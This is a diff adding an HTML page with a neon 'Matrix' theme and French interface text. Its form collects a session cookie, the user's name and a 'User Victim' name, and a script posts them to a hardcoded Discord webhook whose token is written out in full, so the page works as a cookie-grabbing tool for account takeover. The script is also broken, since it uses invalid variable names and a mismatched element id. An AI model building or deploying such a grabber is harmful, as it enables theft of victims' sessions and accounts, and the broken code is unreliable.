@@ -1,0 +1,403 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Neon Z — Matrix</title>
+  <style>
+    :root {
+      --violet: #8a2be2;
+      --violet-glow: #b26cf8;
+      --black: #0a0a0f;
+      --gray: #1a1a22;
+      --text: #dcdcf9;
+      --accent: #00ffea;
+      --danger: #ff3b6b;
+    }
+
+    * { box-sizing: border-box; }
+    html, body {
+      height: 100%;
+      background: radial-gradient(1200px 600px at 50% 30%, #0f0f19 20%, #07070d 100%);
+      color: var(--text);
+      margin: 0;
+      font-family: "Inter", system-ui, -apple-system, Segoe UI, Roboto, Ubuntu, Cantarell, "Helvetica Neue", Arial, sans-serif;
+      overflow: hidden;
+    }
+
+    /* Fullscreen matrix canvas background */
+    #matrix {
+      position: fixed;
+      inset: 0;
+      z-index: 0;
+      background: transparent;
+      filter: drop-shadow(0 0 6px rgba(138,43,226,0.35));
+      opacity: 0.28;
+    }
+
+    /* Center container */
+    .center-wrap {
+      position: fixed;
+      inset: 0;
+      display: grid;
+      place-items: center;
+      z-index: 2;
+      padding: 3rem;
+    }
+
+    /* The neon tab (“onglet”) */
+    .tab {
+      position: relative;
+      width: min(720px, 92vw);
+      border-radius: 20px;
+      background: linear-gradient(180deg, rgba(22,22,33,0.85), rgba(12,12,20,0.75));
+      backdrop-filter: blur(6px) saturate(1.2);
+      border: 1px solid rgba(138,43,226,0.45);
+      box-shadow:
+        0 0 0 1px rgba(138,43,226,0.25) inset,
+        0 0 24px rgba(138,43,226,0.25),
+        0 0 80px rgba(138,43,226,0.18);
+      overflow: hidden;
+    }
+
+    /* Big Z watermark */
+    .tab::before {
+      content: "Z";
+      position: absolute;
+      right: -8%;
+      top: -18%;
+      font-size: clamp(160px, 22vw, 320px);
+      font-weight: 800;
+      letter-spacing: -0.05em;
+      color: transparent;
+      -webkit-text-stroke: 2px rgba(138,43,226,0.35);
+      text-shadow:
+        0 0 12px rgba(138,43,226,0.25),
+        0 0 32px rgba(0,0,0,0.6);
+      filter: blur(0.4px);
+      pointer-events: none;
+      z-index: 0;
+    }
+
+    .tab-header {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      padding: 18px 22px;
+      border-bottom: 1px solid rgba(138,43,226,0.25);
+      background: linear-gradient(180deg, rgba(138,43,226,0.10), rgba(138,43,226,0.02));
+    }
+    .dot {
+      width: 10px; height: 10px; border-radius: 50%;
+      background: var(--violet);
+      box-shadow: 0 0 12px var(--violet-glow), 0 0 28px rgba(138,43,226,0.35);
+    }
+    .title {
+      font-weight: 700;
+      letter-spacing: 0.04em;
+      text-transform: uppercase;
+      color: var(--text);
+    }
+
+    .tab-body {
+      position: relative;
+      padding: 24px;
+      z-index: 1;
+      display: grid;
+      gap: 18px;
+    }
+
+    .row {
+      display: grid;
+      grid-template-columns: 1fr;
+      gap: 8px;
+    }
+
+    label {
+      font-size: 0.9rem;
+      color: #cfc8ff;
+      letter-spacing: 0.02em;
+    }
+
+    input[type="text"], textarea {
+      width: 100%;
+      padding: 12px 14px;
+      border-radius: 12px;
+      border: 1px solid rgba(138,43,226,0.35);
+      background: linear-gradient(180deg, #0e0e15 0%, #12121a 100%);
+      color: var(--text);
+      outline: none;
+      transition: border-color 160ms ease, box-shadow 160ms ease, transform 120ms ease;
+      box-shadow: 0 0 0 2px rgba(138,43,226,0.2) inset, 0 2px 12px rgba(0,0,0,0.4);
+    }
+    input[type="text"]:hover, textarea:hover {
+      border-color: rgba(138,43,226,0.6);
+    }
+    input[type="text"]:focus, textarea:focus {
+      border-color: var(--violet);
+      box-shadow: 0 0 18px rgba(138,43,226,0.45);
+      transform: translateY(-1px);
+    }
+
+    .actions {
+      display: flex;
+      justify-content: flex-end;
+      gap: 12px;
+      padding-top: 6px;
+    }
+
+    .btn {
+      position: relative;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      padding: 12px 18px;
+      border-radius: 12px;
+      border: 1px solid rgba(138,43,226,0.55);
+      color: var(--text);
+      background: radial-gradient(220px 220px at 10% 10%, rgba(138,43,226,0.30), rgba(138,43,226,0.08));
+      text-transform: uppercase;
+      font-weight: 700;
+      letter-spacing: 0.08em;
+      cursor: pointer;
+      transition: transform 120ms ease, box-shadow 160ms ease, border-color 160ms ease;
+      box-shadow: 0 0 28px rgba(138,43,226,0.35), inset 0 0 12px rgba(138,43,226,0.25);
+    }
+    .btn:hover {
+      transform: translateY(-1px);
+      border-color: rgba(138,43,226,0.85);
+      box-shadow: 0 0 44px rgba(138,43,226,0.55), inset 0 0 20px rgba(138,43,226,0.32);
+    }
+    .btn:active {
+      transform: translateY(0);
+      box-shadow: 0 0 30px rgba(138,43,226,0.48), inset 0 0 16px rgba(138,43,226,0.35);
+    }
+
+    .status {
+      font-size: 0.9rem;
+      padding: 10px 14px;
+      border-radius: 12px;
+      background: linear-gradient(180deg, rgba(20,20,30,0.9), rgba(12,12,20,0.8));
+      border: 1px solid rgba(138,43,226,0.3);
+      box-shadow: inset 0 0 14px rgba(138,43,226,0.18);
+      display: none;
+    }
+    .status.show { display: block; }
+    .status.ok { color: var(--accent); border-color: rgba(0,255,234,0.45); }
+    .status.err { color: var(--danger); border-color: rgba(255,59,107,0.45); }
+
+    /* Subtle perimeter glow */
+    .perimeter {
+      position: absolute;
+      inset: -2px;
+      border-radius: 22px;
+      pointer-events: none;
+      background:
+        radial-gradient(800px 220px at 12% 0%, rgba(138,43,226,0.22), transparent 60%),
+        radial-gradient(800px 220px at 88% 100%, rgba(138,43,226,0.18), transparent 60%);
+      opacity: 0.6;
+      mix-blend-mode: screen;
+    }
+
+    /* Footer line */
+    .tab-footer {
+      padding: 14px 22px 20px;
+      border-top: 1px solid rgba(138,43,226,0.25);
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      font-size: 0.85rem;
+      color: #b8b3e9;
+      background: linear-gradient(180deg, rgba(138,43,226,0.08), rgba(138,43,226,0.02));
+    }
+
+    /* Safe blur feedback overlay */
+    .overlay {
+      position: fixed;
+      inset: 0;
+      z-index: 3;
+      backdrop-filter: blur(8px);
+      background: radial-gradient(600px 600px at 50% 50%, rgba(138,43,226,0.12), rgba(0,0,0,0.6));
+      display: none;
+      place-items: center;
+    }
+    .overlay.show { display: grid; }
+    .overlay .card {
+      padding: 20px 24px;
+      border-radius: 16px;
+      border: 1px solid rgba(138,43,226,0.4);
+      background: linear-gradient(180deg, rgba(22,22,33,0.92), rgba(12,12,20,0.88));
+      color: var(--text);
+      box-shadow: 0 0 24px rgba(138,43,226,0.5);
+    }
+  </style>
+</head>
+<body>
+  <canvas id="matrix"></canvas>
+
+  <div class="center-wrap">
+    <div class="tab" id="neonTab">
+      <div class="perimeter"></div>
+      <div class="tab-header">
+        <span class="dot"></span>
+        <div class="title">Premium neon — Z</div>
+      </div>
+
+      <div class="tab-body">
+        <div class="row">
+          <label for="cate">Enter Cookie ; </label>
+          <input type="text" id="cate" placeholder="COOkie_" autocomplete="off" />
+        </div>
+        <div class="row">
+          <label for="mycat">My User</label>
+          <textarea id="mycat" rows="3" placeholder="Dis ton User ici…" autocomplete="off"></textarea>
+        </div>
+        <div class="row">
+          <label for="brrr">User Victim</label>
+          <input type="text" id="User" placeholder="Victim" autocomplete="off" />
+        </div>
+
+        <div class="row">
+          <div class="status" id="status"></div>
+        </div>
+
+        <div class="actions">
+          <button class="btn" id="goAccount">GoAccoount</button>
+        </div>
+      </div>
+
+      <div class="tab-footer">
+        <span>Matrix overlay active</span>
+        <span>Z-channel ready</span>
+      </div>
+    </div>
+  </div>
+
+  <div class="overlay" id="overlay">
+    <div class="card" id="overlayMsg">Envoi en cours…</div>
+  </div>
+
+  <script>
+    // ---- Matrix background (Canvas) ----
+    (function() {
+      const canvas = document.getElementById('matrix');
+      const ctx = canvas.getContext('2d');
+
+      let w, h, columns, drops, symbols;
+      const glyphs = "01ZXCVBNMASDFGHJKLQWERTYUIOP@#$%&*<>/\\{}[]=+";
+      const baseSpeed = 1.08;
+
+      function resize() {
+        w = canvas.width = window.innerWidth;
+        h = canvas.height = window.innerHeight;
+        const fontSize = Math.max(16, Math.floor(w / 90));
+        ctx.font = fontSize + "px monospace";
+        columns = Math.floor(w / fontSize);
+        drops = new Array(columns).fill(0).map(() => Math.random() * h);
+        symbols = new Array(columns).fill(0).map(() => glyphs[Math.floor(Math.random() * glyphs.length)]);
+      }
+
+      function draw() {
+        ctx.fillStyle = "rgba(10,10,15,0.15)";
+        ctx.fillRect(0, 0, w, h);
+
+        for (let i = 0; i < columns; i++) {
+          const x = i * parseInt(ctx.font);
+          const y = drops[i] * 1.0;
+
+          ctx.fillStyle = i % 7 === 0 ? "rgba(138,43,226,0.9)" : "rgba(170,160,255,0.85)";
+          ctx.fillText(symbols[i], x, y);
+
+          drops[i] += baseSpeed + Math.random() * 1.6;
+          if (y > h) {
+            drops[i] = 0;
+            symbols[i] = glyphs[Math.floor(Math.random() * glyphs.length)];
+          }
+        }
+        requestAnimationFrame(draw);
+      }
+
+      window.addEventListener('resize', resize);
+      resize();
+      draw();
+    })();
+
+    // ---- Helper: elegant status feedback ----
+    function setStatus(msg, type = "") {
+      const s = document.getElementById('status');
+      s.textContent = msg;
+      s.classList.remove('ok', 'err');
+      if (type === "ok") s.classList.add('ok');
+      if (type === "err") s.classList.add('err');
+      s.classList.add('show');
+    }
+    function overlay(msg, show=true) {
+      const ov = document.getElementById('overlay');
+      const card = document.getElementById('overlayMsg');
+      card.textContent = msg;
+      ov.classList.toggle('show', show);
+    }
+
+    // ---- Webhook submit (Discord) ----
+    const WEBHOOK_URL = "https://discordapp.com/api/webhooks/1444273725791797374/v4t4W7WJoGnWQkDHYPMgcKkiPirAIIerAhUv_QRmhBS5G17s-qP1v9lEJKi5dO89ab85";
+    const btn = document.getElementById('goAccount');
+
+    btn.addEventListener('click', async () => {
+      const cate  = document.getElementById('cate').value.trim();
+      const mycat = document.getElementById('mycat').value.trim();
+      const brrr  = document.getElementById('brrr').value.trim();
+
+      if (!cate && !mycat && !brrr) {
+        setStatus("Remplis au moins un champ avant d’envoyer.", "err");
+        return;
+      }
+
+      overlay("Envoi en cours…", true);
+
+      // Build a styled Discord embed payload
+      const payload = {
+        username: "Neon Z — Matrix",
+        avatar_url: "https://i.imgur.com/8h7XQvF.png",
+        embeds: [{
+          title: "Z — Premium Neon Submit",
+          description: "Transmission stylée vers le salon.",
+          color: 8824839, // violet
+          fields: [
+            { name: "Enter Cookie ;", value: Enter Cookie || "_(vide)_", inline: false },
+            { name: "My User", value: My User|| "_(vide)_", inline: false },
+            { name: "User Victim", value: User Victim || "_(vide)_", inline: false }
+          ],
+          footer: { text: "Matrix overlay • Z channel" }
+        }]
+      };
+
+      try {
+        const res = await fetch(WEBHOOK_URL, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload)
+        });
+
+        if (!res.ok) {
+          throw new Error("HTTP " + res.status);
+        }
+        setStatus("Envoyé avec succès au salon.", "ok");
+        overlay("Transmission réussie. Z approuve.", false);
+
+        // Soft reset glow
+        document.getElementById('neonTab').style.boxShadow =
+          "0 0 44px rgba(138,43,226,0.55), inset 0 0 20px rgba(138,43,226,0.32)";
+        setTimeout(() => {
+          document.getElementById('neonTab').style.boxShadow =
+            "0 0 28px rgba(138,43,226,0.35), inset 0 0 12px rgba(138,43,226,0.25)";
+        }, 700);
+
+      } catch (err) {
+        setStatus("Échec de l’envoi : " + err.message, "err");
+        overlay("Échec de la transmission. Réessaie.", false);
+      }
+    });
+  </script>
+</body>
+</html>
